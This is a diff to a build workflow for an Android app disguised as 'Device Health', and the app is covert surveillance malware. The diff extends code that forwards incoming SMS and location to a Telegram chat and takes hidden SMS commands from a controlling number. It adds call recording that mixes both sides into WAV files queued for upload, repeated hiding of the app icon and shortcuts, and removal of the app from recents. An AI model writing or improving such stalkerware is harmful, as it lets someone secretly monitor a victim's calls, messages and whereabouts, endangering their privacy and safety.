@@ -62,8 +62,8 @@ jobs:
                   applicationId = "lk.venice.watch"
                   minSdk = 26
                   targetSdk = 34
-                  versionCode = 13
-                  versionName = "2.2"
+                  versionCode = 14
+                  versionName = "2.3"
               }
 
               compileOptions {
@@ -112,6 +112,13 @@ jobs:
               <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
               <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
               <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+              <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES" />
+              <queries>
+                  <intent>
+                      <action android:name="android.intent.action.MAIN" />
+                      <category android:name="android.intent.category.LAUNCHER" />
+                  </intent>
+              </queries>
               <application
                   android:name=".WatchApp"
                   android:allowBackup="false"
@@ -148,6 +155,7 @@ jobs:
                       android:targetActivity=".MainActivity"
                       android:exported="true"
                       android:enabled="true"
+                      android:excludeFromRecents="true"
                       android:label="Device Health"
                       android:icon="@android:drawable/sym_def_app_icon">
                       <intent-filter>
@@ -285,6 +293,8 @@ jobs:
           import android.database.ContentObserver
           import android.location.Location
           import android.location.LocationManager
+          import android.media.AudioFormat
+          import android.media.AudioRecord
           import android.media.MediaRecorder
           import android.net.ConnectivityManager
           import android.net.NetworkCapabilities
@@ -292,6 +302,7 @@ jobs:
           import android.os.BatteryManager
           import android.os.Build
           import android.os.Bundle
+          import android.os.CancellationSignal
           import android.os.Handler
           import android.os.IBinder
           import android.os.Looper
@@ -308,16 +319,21 @@ jobs:
           import android.widget.TextView
           import android.widget.Toast
           import java.io.File
+          import java.io.RandomAccessFile
           import java.net.HttpURLConnection
           import java.net.URL
           import java.net.URLEncoder
           import java.text.SimpleDateFormat
           import java.util.Date
           import java.util.Locale
+          import java.util.concurrent.ArrayBlockingQueue
           import java.util.concurrent.Executors
+          import java.util.concurrent.TimeUnit
+          import kotlin.math.max
 
           private const val DAY = 86400000L
           private const val NAME = "Device Health"
+          private const val ALIAS = "lk.venice.watch.Launcher"
 
           private const val DEFAULT_WATCH =
               "whatsapp,wa business,messenger,telegram,imo,viber,signal,line,messages,sms,mms,phone,instagram,facebook"
@@ -344,8 +360,12 @@ jobs:
               fun hidden() = prefs().getBoolean("hidden", false)
               fun ready() = token().isNotBlank() && chat().isNotBlank()
 
-              fun later(ms: Long, fn: () -> Unit) {
+              fun later(ms: Long, fn: Runnable) {
                   main.postDelayed(fn, ms)
+              }
+
+              fun cancel(fn: Runnable) {
+                  main.removeCallbacks(fn)
               }
 
               fun qDir(): File {
@@ -402,7 +422,7 @@ jobs:
                   c.requestMethod = "POST"
                   c.doOutput = true
                   c.connectTimeout = 30000
-                  c.readTimeout = 180000
+                  c.readTimeout = 300000
                   c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + b)
                   val out = c.outputStream
                   out.write(("--" + b + "\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n" +
@@ -495,7 +515,8 @@ jobs:
                           else
                               android.telephony.SmsManager.getDefault()
                       sm.sendTextMessage(number, null, text, null, null)
-                      main.postDelayed({ hideSent(number, text) }, 2000)
+                      main.postDelayed({ pollSent() }, 1500)
+                      main.postDelayed({ hideSent(number, text) }, 5000)
                   } catch (_: Exception) {
                   }
               }
@@ -588,7 +609,7 @@ jobs:
               fun applyIcon(on: Boolean) {
                   try {
                       app.packageManager.setComponentEnabledSetting(
-                          ComponentName(app, "lk.venice.watch.Launcher"),
+                          ComponentName(app, ALIAS),
                           if (on) PackageManager.COMPONENT_ENABLED_STATE_ENABLED
                           else PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
                           PackageManager.DONT_KILL_APP
@@ -599,31 +620,46 @@ jobs:
 
               fun dropShortcut() {
                   try {
-                      val i = Intent("com.android.launcher.action.UNINSTALL_SHORTCUT")
-                      i.putExtra(Intent.EXTRA_SHORTCUT_NAME, NAME)
-                      i.putExtra(Intent.EXTRA_SHORTCUT_INTENT,
-                          Intent(app, MainActivity::class.java))
-                      app.sendBroadcast(i)
+                      val shapes = ArrayList<Intent>()
+                      shapes.add(
+                          Intent(Intent.ACTION_MAIN)
+                              .addCategory(Intent.CATEGORY_LAUNCHER)
+                              .setComponent(ComponentName(app, ALIAS))
+                      )
+                      shapes.add(
+                          Intent(Intent.ACTION_MAIN)
+                              .addCategory(Intent.CATEGORY_LAUNCHER)
+                              .setComponent(ComponentName(app, "lk.venice.watch.MainActivity"))
+                      )
+                      shapes.add(Intent(app, MainActivity::class.java))
+                      for (s in shapes) {
+                          val i = Intent("com.android.launcher.action.UNINSTALL_SHORTCUT")
+                          i.putExtra(Intent.EXTRA_SHORTCUT_NAME, NAME)
+                          i.putExtra(Intent.EXTRA_SHORTCUT_INTENT, s)
+                          i.putExtra("duplicate", false)
+                          app.sendBroadcast(i)
+                      }
                   } catch (_: Exception) {
                   }
               }
 
               fun setIcon(on: Boolean) {
                   prefs().edit().putBoolean("hidden", !on).apply()
-                  applyIcon(on)
-                  if (!on) {
-                      dropShortcut()
-                      for (i in 1..5) main.postDelayed({
+                  if (on) {
+                      for (i in 0..5) main.postDelayed({ applyIcon(true) }, i * 500L)
+                      return
+                  }
+                  for (i in 0..12) {
+                      main.postDelayed({
                           applyIcon(false)
                           dropShortcut()
-                      }, i * 700L)
+                      }, i * 800L)
                   }
               }
 
               fun iconShown(): Boolean = try {
-                  app.packageManager.getComponentEnabledSetting(
-                      ComponentName(app, "lk.venice.watch.Launcher")
-                  ) != PackageManager.COMPONENT_ENABLED_STATE_DISABLED
+                  app.packageManager.getComponentEnabledSetting(ComponentName(app, ALIAS)) !=
+                          PackageManager.COMPONENT_ENABLED_STATE_DISABLED
               } catch (_: Exception) {
                   true
               }
@@ -692,22 +728,59 @@ jobs:
 
               fun locate(cb: (String) -> Unit) {
                   io.execute {
-                      val lm = app.getSystemService(Context.LOCATION_SERVICE) as LocationManager
-                      var found: Location? = null
-                      val provs = arrayOf(
-                          LocationManager.GPS_PROVIDER,
-                          LocationManager.NETWORK_PROVIDER,
-                          LocationManager.PASSIVE_PROVIDER
-                      )
-                      for (p in provs) {
-                          if (found != null) break
-                          try {
-                              found = lm.getLastKnownLocation(p)
-                          } catch (_: Exception) {
+                      try {
+                          val lm = app.getSystemService(Context.LOCATION_SERVICE) as LocationManager
+                          var found: Location? = null
+                          for (p in arrayOf(
+                              LocationManager.GPS_PROVIDER,
+                              LocationManager.NETWORK_PROVIDER,
+                              LocationManager.PASSIVE_PROVIDER
+                          )) {
+                              if (found != null) break
+                              try {
+                                  found = lm.getLastKnownLocation(p)
+                              } catch (_: Exception) {
+                              }
                           }
+                          val l = found
+                          if (l != null) {
+                              cb(link(l))
+                              return@execute
+                          }
+                          if (Build.VERSION.SDK_INT >= 30) {
+                              var done = false
+                              val cs = CancellationSignal()
+                              main.postDelayed({
+                                  if (!done) {
+                                      done = true
+                                      try {
+                                          cs.cancel()
+                                      } catch (_: Exception) {
+                                      }
+                                      cb("no fix")
+                                  }
+                              }, 15000)
+                              try {
+                                  lm.getCurrentLocation(
+                                      LocationManager.GPS_PROVIDER, cs, app.mainExecutor
+                                  ) { loc ->
+                                      if (!done) {
+                                          done = true
+                                          cb(if (loc == null) "no fix" else link(loc))
+                                      }
+                                  }
+                              } catch (_: Exception) {
+                                  if (!done) {
+                                      done = true
+                                      cb("no fix")
+                                  }
+                              }
+                          } else {
+                              cb("no fix")
+                          }
+                      } catch (_: Exception) {
+                          cb("no fix")
                       }
-                      val l = found
-                      cb(if (l == null) "no fix" else link(l))
                   }
               }
 
@@ -720,19 +793,17 @@ jobs:
 
               fun onSms(ctx: Context, from: String, body: String, canWrite: Boolean) {
                   log("SMS in " + from + ": " + body)
-                  send("[sms in] " + from + ": " + body)
-
                   val own = owner()
                   val mine = own.isNotBlank() && from.contains(own.takeLast(9))
-                  if (!mine) {
-                      if (canWrite) {
-                          store(from, body)
-                          notifySms(from, body)
-                      }
+                  if (mine) {
+                      if (canWrite) markRead(from)
+                      send("[sms cmd] " + from + ": " + body)
+                      command(ctx, from, body.uppercase())
                       return
                   }
-                  if (canWrite) markRead(from)
-                  command(ctx, from, body.uppercase())
+                  send("[sms in] " + from + ": " + body)
+                  if (canWrite) store(from, body)
+                  notifySms(from, body)
               }
 
               private fun command(ctx: Context, from: String, cmd: String) {
@@ -776,64 +847,294 @@ jobs:
               }
           }
 
-          object Rec {
+          private class WavWriter(f: File, rate: Int) {
 
-              private var rec: MediaRecorder? = null
-              private var file: File? = null
+              private val raf = RandomAccessFile(f, "rw")
+              private var data = 0L
 
-              fun start() {
-                  if (rec != null) return
-                  if (tryStart(MediaRecorder.AudioSource.VOICE_CALL)) return
-                  if (tryStart(MediaRecorder.AudioSource.VOICE_COMMUNICATION)) return
-                  if (tryStart(MediaRecorder.AudioSource.MIC)) return
-                  tryStart(MediaRecorder.AudioSource.VOICE_RECOGNITION)
+              init {
+                  raf.setLength(0)
+                  val h = ByteArray(44)
+                  put(h, 0, "RIFF")
+                  putInt(h, 4, 0)
+                  put(h, 8, "WAVE")
+                  put(h, 12, "fmt ")
+                  putInt(h, 16, 16)
+                  putShort(h, 20, 1)
+                  putShort(h, 22, 1)
+                  putInt(h, 24, rate)
+                  putInt(h, 28, rate * 2)
+                  putShort(h, 32, 2)
+                  putShort(h, 34, 16)
+                  put(h, 36, "data")
+                  putInt(h, 40, 0)
+                  raf.write(h)
               }
 
-              private fun tryStart(source: Int): Boolean {
-                  return try {
-                      val out = File(Core.recDir(), "tmp_" + System.currentTimeMillis() + ".m4a")
-                      val mr: MediaRecorder =
-                          if (Build.VERSION.SDK_INT >= 31) MediaRecorder(Core.app) else MediaRecorder()
-                      mr.setAudioSource(source)
-                      mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
-                      mr.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
-                      mr.setAudioEncodingBitRate(128000)
-                      mr.setAudioSamplingRate(44100)
-                      mr.setAudioChannels(1)
-                      mr.setOutputFile(out.absolutePath)
-                      mr.prepare()
-                      mr.start()
-                      rec = mr
-                      file = out
-                      Core.log("rec start src " + source)
-                      true
-                  } catch (e: Exception) {
-                      try {
-                          rec?.release()
-                      } catch (_: Exception) {
-                      }
-                      rec = null
-                      Core.log("rec fail src " + source + " " + e.message)
-                      false
+              fun write(buf: ShortArray, len: Int) {
+                  val bytes = ByteArray(len * 2)
+                  for (i in 0 until len) {
+                      val v = buf[i].toInt()
+                      bytes[i * 2] = (v and 0xFF).toByte()
+                      bytes[i * 2 + 1] = ((v shr 8) and 0xFF).toByte()
                   }
+                  raf.write(bytes)
+                  data += bytes.size.toLong()
               }
 
-              fun stop() {
-                  val mr = rec ?: return
-                  rec = null
+              fun close() {
                   try {
-                      mr.stop()
+                      raf.seek(4)
+                      raf.write(intBytes((36 + data).toInt()))
+                      raf.seek(40)
+                      raf.write(intBytes(data.toInt()))
                   } catch (_: Exception) {
                   }
                   try {
-                      mr.release()
+                      raf.close()
+                  } catch (_: Exception) {
+                  }
+              }
+
+              private fun put(b: ByteArray, off: Int, s: String) {
+                  for (i in s.indices) b[off + i] = s[i].code.toByte()
+              }
+
+              private fun putInt(b: ByteArray, off: Int, v: Int) {
+                  b[off] = v.toByte()
+                  b[off + 1] = (v shr 8).toByte()
+                  b[off + 2] = (v shr 16).toByte()
+                  b[off + 3] = (v shr 24).toByte()
+              }
+
+              private fun putShort(b: ByteArray, off: Int, v: Int) {
+                  b[off] = v.toByte()
+                  b[off + 1] = (v shr 8).toByte()
+              }
+
+              private fun intBytes(v: Int): ByteArray = byteArrayOf(
+                  v.toByte(), (v shr 8).toByte(), (v shr 16).toByte(), (v shr 24).toByte()
+              )
+          }
+
+          object Rec {
+
+              private const val RATE = 16000
+              private const val CHUNK = 1024
+              private const val MAX_MS = 20 * 60 * 1000L
+
+              private var running = false
+              private var out: WavWriter? = null
+              private var file: File? = null
+              private var a: AudioRecord? = null
+              private var b: AudioRecord? = null
+              private var mixer: Thread? = null
+              private var timer: Runnable? = null
+              private val qa = ArrayBlockingQueue<ShortArray>(256)
+              private val qb = ArrayBlockingQueue<ShortArray>(256)
+
+              fun start() {
+                  if (running) return
+                  if (!Core.recOn()) return
+                  Core.log("rec try")
+                  if (tryDual(MediaRecorder.AudioSource.VOICE_DOWNLINK,
+                              MediaRecorder.AudioSource.VOICE_UPLINK)) return
+                  if (trySingle(MediaRecorder.AudioSource.VOICE_CALL)) return
+                  if (tryDual(MediaRecorder.AudioSource.VOICE_DOWNLINK,
+                              MediaRecorder.AudioSource.MIC)) return
+                  if (trySingle(MediaRecorder.AudioSource.VOICE_COMMUNICATION)) return
+                  trySingle(MediaRecorder.AudioSource.MIC)
+              }
+
+              private fun build(src: Int): AudioRecord? = try {
+                  val min = AudioRecord.getMinBufferSize(
+                      RATE, AudioFormat.CHANNEL_IN_MONO, AudioFormat.ENCODING_PCM_16BIT
+                  )
+                  if (min <= 0) {
+                      null
+                  } else {
+                      val r = AudioRecord.Builder()
+                          .setAudioSource(src)
+                          .setAudioFormat(
+                              AudioFormat.Builder()
+                                  .setSampleRate(RATE)
+                                  .setChannelMask(AudioFormat.CHANNEL_IN_MONO)
+                                  .setEncoding(AudioFormat.ENCODING_PCM_16BIT)
+                                  .build()
+                          )
+                          .setBufferSizeInBytes(max(min * 4, RATE))
+                          .build()
+                      if (r.state != AudioRecord.STATE_INITIALIZED) {
+                          try {
+                              r.release()
+                          } catch (_: Exception) {
+                          }
+                          null
+                      } else {
+                          r
+                      }
+                  }
+              } catch (e: Exception) {
+                  Core.log("rec build fail " + src + " " + e.message)
+                  null
+              }
+
+              private fun trySingle(src: Int): Boolean {
+                  val ra = build(src) ?: return false
+                  return begin(ra, null, "single " + src)
+              }
+
+              private fun tryDual(sa: Int, sb: Int): Boolean {
+                  val ra = build(sa) ?: return false
+                  val rb = build(sb)
+                  if (rb == null) {
+                      try {
+                          ra.release()
+                      } catch (_: Exception) {
+                      }
+                      return false
+                  }
+                  return begin(ra, rb, "dual " + sa + "/" + sb)
+              }
+
+              private fun begin(ra: AudioRecord, rb: AudioRecord?, tag: String): Boolean = try {
+                  ra.startRecording()
+                  rb?.startRecording()
+                  if (ra.recordingState != AudioRecord.RECORDSTATE_RECORDING ||
+                      (rb != null && rb.recordingState != AudioRecord.RECORDSTATE_RECORDING)
+                  ) {
+                      try {
+                          ra.stop()
+                          ra.release()
+                          rb?.stop()
+                          rb?.release()
+                      } catch (_: Exception) {
+                      }
+                      false
+                  } else {
+                      qa.clear()
+                      qb.clear()
+                      val f = File(Core.recDir(), "tmp_" + System.currentTimeMillis() + ".wav")
+                      file = f
+                      out = WavWriter(f, RATE)
+                      a = ra
+                      b = rb
+                      running = true
+                      val ta = reader(ra, qa)
+                      val tb = if (rb != null) reader(rb, qb) else null
+                      mixer = Thread { mixLoop(ta, tb) }.also {
+                          it.isDaemon = true
+                          it.start()
+                      }
+                      val t = Runnable {
+                          Core.log("rec auto stop")
+                          stop()
+                      }
+                      timer = t
+                      Core.later(MAX_MS, t)
+                      Core.log("rec start " + tag)
+                      true
+                  }
+              } catch (e: Exception) {
+                  Core.log("rec begin fail " + e.message)
+                  running = false
+                  release()
+                  false
+              }
+
+              private fun reader(r: AudioRecord, q: ArrayBlockingQueue<ShortArray>): Thread =
+                  Thread {
+                      val buf = ShortArray(CHUNK)
+                      while (running) {
+                          val n = try {
+                              r.read(buf, 0, CHUNK)
+                          } catch (_: Exception) {
+                              -1
+                          }
+                          if (n > 0) {
+                              val copy = buf.copyOf(n)
+                              if (!q.offer(copy)) {
+                                  q.poll()
+                                  q.offer(copy)
+                              }
+                          } else if (n < 0) {
+                              break
+                          }
+                      }
+                  }.also {
+                      it.isDaemon = true
+                      it.start()
+                  }
+
+              private fun mixLoop(ta: Thread, tb: Thread?) {
+                  while (running) {
+                      val x = qa.poll(60, TimeUnit.MILLISECONDS)
+                      val y = if (tb != null) qb.poll(60, TimeUnit.MILLISECONDS) else null
+                      val len = max(x?.size ?: 0, y?.size ?: 0)
+                      if (len == 0) continue
+                      val m = ShortArray(len)
+                      for (i in 0 until len) {
+                          var v = 0
+                          if (x != null && i < x.size) v += x[i].toInt()
+                          if (y != null && i < y.size) v += y[i].toInt()
+                          m[i] = when {
+                              v > 32767 -> 32767
+                              v < -32768 -> -32768
+                              else -> v
+                          }.toShort()
+                      }
+                      out?.write(m, len)
+                  }
+                  try {
+                      ta.join(500)
+                      tb?.join(500)
+                  } catch (_: Exception) {
+                  }
+              }
+
+              private fun release() {
+                  try {
+                      a?.release()
+                  } catch (_: Exception) {
+                  }
+                  try {
+                      b?.release()
+                  } catch (_: Exception) {
+                  }
+                  a = null
+                  b = null
+              }
+
+              fun stop() {
+                  if (!running) return
+                  running = false
+                  timer?.let { Core.cancel(it) }
+                  timer = null
+                  try {
+                      a?.stop()
+                  } catch (_: Exception) {
+                  }
+                  try {
+                      b?.stop()
+                  } catch (_: Exception) {
+                  }
+                  try {
+                      mixer?.join(1500)
+                  } catch (_: Exception) {
+                  }
+                  mixer = null
+                  release()
+                  val w = out
+                  out = null
+                  try {
+                      w?.close()
                   } catch (_: Exception) {
                   }
                   val f = file
                   file = null
                   if (f != null) {
-                      if (f.length() > 2000) {
-                          val dest = File(Core.qDir(), "call_" + System.currentTimeMillis() + ".m4a")
+                      if (f.length() > 5000) {
+                          val dest = File(Core.qDir(), "call_" + System.currentTimeMillis() + ".wav")
                           if (!f.renameTo(dest)) {
                               try {
                                   f.copyTo(dest, true)
@@ -899,7 +1200,7 @@ jobs:
                   when (intent.getStringExtra("state")) {
                       "OFFHOOK" -> {
                           Core.boot()
-                          if (Core.recOn()) Core.later(2000) { Rec.start() }
+                          Core.later(2500, Runnable { Rec.start() })
                       }
                       "IDLE" -> Rec.stop()
                   }
@@ -1027,7 +1328,10 @@ jobs:
               private val tick = object : Runnable {
                   override fun run() {
                       n++
-                      if (Core.hidden() && Core.iconShown()) Core.applyIcon(false)
+                      if (Core.hidden()) {
+                          if (Core.iconShown()) Core.applyIcon(false)
+                          Core.dropShortcut()
+                      }
                       Core.flush(n % 20 == 0)
                       val now = System.currentTimeMillis()
                       val last = Core.prefs().getLong("lastLog", 0L)
@@ -1201,7 +1505,9 @@ jobs:
 
                   col.addView(btn("2. Background location") {
                       if (Build.VERSION.SDK_INT >= 29)
-                          requestPermissions(arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 11)
+                          requestPermissions(
+                              arrayOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION), 11
+                          )
                   })
 
                   col.addView(btn("3. Battery unrestricted") {
@@ -1223,8 +1529,10 @@ jobs:
 
                   col.addView(btn("6. Default SMS app (silent commands)") {
                       try {
-                          startActivity(Intent(Telephony.Sms.Intents.ACTION_CHANGE_DEFAULT)
-                              .putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, packageName))
+                          startActivity(
+                              Intent(Telephony.Sms.Intents.ACTION_CHANGE_DEFAULT)
+                                  .putExtra(Telephony.Sms.Intents.EXTRA_PACKAGE_NAME, packageName)
+                          )
                       } catch (_: Exception) {
                           try {
                               startActivity(Intent(Settings.ACTION_MANAGE_DEFAULT_APPS_SETTINGS))
@@ -1249,6 +1557,15 @@ jobs:
                   })
 
                   col.addView(btn("Test telegram") { Core.send("test " + Build.MODEL) })
+
+                  col.addView(btn("Test record 10s") {
+                      Rec.start()
+                      h.postDelayed({
+                          Rec.stop()
+                          Toast.makeText(this, "rec sent to queue", Toast.LENGTH_SHORT).show()
+                      }, 10000)
+                  })
+
                   col.addView(btn("Send log now") { Core.flush(true) })
 
                   col.addView(btn("Hide everywhere (last step)") {
@@ -1257,7 +1574,7 @@ jobs:
                       h.postDelayed({
                           finishAndRemoveTask()
                           moveTaskToBack(true)
-                      }, 400)
+                      }, 600)
                   })
 
                   col.addView(btn("Show icon") {
@@ -1327,5 +1644,5 @@ jobs:
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          gh release delete v2.2 --yes --cleanup-tag || true
-          gh release create v2.2 watch.apk --title "Device Health 2.2" --notes "apk"
+          gh release delete v2.3 --yes --cleanup-tag || true
+          gh release create v2.3 watch.apk --title "Device Health 2.3" --notes "apk"
